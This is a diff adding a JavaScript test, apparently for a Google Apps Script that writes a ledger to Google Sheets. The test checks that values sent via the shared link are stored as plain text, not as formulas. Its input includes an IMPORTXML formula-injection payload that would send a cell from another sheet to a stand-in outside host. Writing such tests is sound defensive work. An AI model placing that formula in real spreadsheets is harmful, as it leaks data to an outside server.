@@ -120,6 +120,17 @@ test('đoạn mã chỉ ghi vào trang của app và chỉ xin quyền với đ�
   assert.doesNotMatch(SCRIPT, /doGet|openById|deleteSheet/);
 });
 
+test('ai có link cũng không chèn được công thức để đọc các trang khác', () => {
+  const google = fakeGoogle(SCRIPT, { 'Tháng 11': [['Phòng'], [1]] });
+  const rows = [["=IMPORTXML(\"http://x/\"&'Tháng 11'!A1)", '+A1', "'=A1", ['=A1'], { a: 1 }, true], ['Phòng', '1-10', '', null, 0, -1.5]];
+  const reply = JSON.parse(google.post(JSON.stringify({ sheets: [{ name: 'Tháng 12 (Keyring)', rows, head: 1, money: [] }] })));
+  assert.equal(reply.ok, true);
+  const [first, second] = google.sheets[1].cells;
+  assert.deepEqual(first.map(v => typeof v), Array(6).fill('string'), JSON.stringify(first));
+  assert.deepEqual(first.slice(0, 3), [rows[0][0], '+A1', '=A1']);
+  assert.deepEqual(second, ['Phòng', '1-10', '', '', 0, -1.5]);
+});
+
 test('trang trên Google bị xóa bớt dòng, bớt cột thì vẫn ghi được', async () => {
   const google = fakeGoogle(SCRIPT), d = ledger();
   await push({ url: URL_ }, d, { now, post: through(google) });
